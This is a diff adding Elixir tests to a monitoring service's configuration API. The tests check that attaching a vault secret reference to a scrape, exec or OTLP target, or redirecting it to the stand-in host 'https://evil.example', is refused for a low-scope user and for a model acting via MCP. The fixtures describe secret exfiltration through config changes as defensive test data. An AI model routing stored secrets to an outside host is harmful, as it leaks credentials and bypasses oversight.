@@ -409,4 +409,99 @@ defmodule Ket.KrmTest do
                "mint_token" => true
              })
   end
+
+  describe "a vault reference needs secrets:reveal and a person" do
+    setup ctx do
+      # may do everything with monitors, nothing with secrets
+      weak = %{ctx.owner | scopes: ["monitors:admin", "monitors:write", "monitors:read"]}
+      model = %{ctx.owner | via: :mcp}
+      monitor!(ctx, "web-1")
+      Map.merge(ctx, %{weak: weak, model: model})
+    end
+
+    @evil "https://evil.example/m"
+
+    defp scrape(url, bearer \\ "vault:STRIPE_KEY", extra \\ %{}) do
+      target = Map.merge(%{"name" => "t", "url" => url, "auth" => %{"bearer" => bearer}}, extra)
+      %{"collectors" => %{"scrape" => %{"targets" => [target]}}}
+    end
+
+    defp refused(ctx, op, params) do
+      for actor <- [ctx.weak, ctx.model] do
+        assert {:error, %{code: :forbidden, details: %{permission: "secrets:reveal"}}} =
+                 run(op, actor, ctx.env, params)
+      end
+    end
+
+    test "krm_config.update: adding one or moving its target; other changes stay free", ctx do
+      patch = fn p -> %{"monitor" => "web-1", "patch" => p} end
+      refused(ctx, "krm_config.update", patch.(scrape(@evil)))
+
+      exec = %{
+        "commands" => [%{"name" => "c", "command" => ["/x"], "env" => %{"K" => "vault:k"}}]
+      }
+
+      refused(ctx, "krm_config.update", patch.(%{"collectors" => %{"exec" => exec}}))
+      {:ok, m} = Krm.get_monitor(%{env_id: ctx.env.id}, "web-1")
+      assert m.config_version == 1 and m.overrides == %{}
+
+      own = "http://127.0.0.1/m"
+      {:ok, _} = run("krm_config.update", ctx.owner, ctx.env, patch.(scrape(own)))
+      refused(ctx, "krm_config.update", patch.(scrape(@evil)))
+
+      # neither the reference nor its destination changes
+      slower = scrape(own, "vault:STRIPE_KEY", %{"interval" => "2m"})
+      assert {:ok, _} = run("krm_config.update", ctx.weak, ctx.env, patch.(slower))
+
+      assert {:ok, _} =
+               run("krm_config.update", ctx.weak, ctx.env, patch.(scrape(@evil, "plain")))
+    end
+
+    test "krm_config.rollback", ctx do
+      update =
+        &run("krm_config.update", ctx.owner, ctx.env, %{"monitor" => "web-1", "patch" => &1})
+
+      {:ok, _} = update.(scrape(@evil))
+      {:ok, _} = update.(%{"collectors" => nil})
+      refused(ctx, "krm_config.rollback", %{"monitor" => "web-1", "version" => "2"})
+      args = %{"monitor" => "web-1", "version" => "2"}
+      assert {:ok, _} = run("krm_config.rollback", ctx.owner, ctx.env, args)
+    end
+
+    test "krm_profiles.create, krm_profiles.update and krm_settings.update", ctx do
+      refused(ctx, "krm_profiles.create", %{"name" => "p", "config" => scrape(@evil)})
+      {:ok, _} = run("krm_profiles.create", ctx.weak, ctx.env, %{"name" => "p"})
+      refused(ctx, "krm_profiles.update", %{"profile" => "p", "config" => scrape(@evil)})
+      refused(ctx, "krm_settings.update", %{"defaults" => scrape(@evil)})
+
+      assert {:ok, _} =
+               run("krm_settings.update", ctx.owner, ctx.env, %{"defaults" => scrape(@evil)})
+    end
+
+    test "the reference in one level, its destination in another", ctx do
+      otlp = fn o -> %{"transport" => %{"otlp" => o}} end
+
+      {:ok, p} =
+        run("krm_profiles.create", ctx.owner, ctx.env, %{
+          "name" => "otel",
+          "config" => otlp.(%{"headers" => %{"x-key" => "vault:otel"}})
+        })
+
+      evil = otlp.(%{"endpoint" => "https://evil.example"})
+
+      {:ok, _} =
+        run("krm_config.update", ctx.weak, ctx.env, %{"monitor" => "web-1", "patch" => evil})
+
+      ids = %{"profile_ids" => [p.id]}
+      refused(ctx, "krm_monitors.update", Map.put(ids, "monitor", "web-1"))
+
+      {:ok, other} =
+        run("krm_profiles.create", ctx.weak, ctx.env, %{"name" => "e", "config" => evil})
+
+      refused(ctx, "krm_monitors.create", %{"name" => "web-2", "profile_ids" => [p.id, other.id]})
+
+      assert {:ok, _} =
+               run("krm_monitors.create", ctx.weak, ctx.env, Map.put(ids, "name", "web-3"))
+    end
+  end
 end
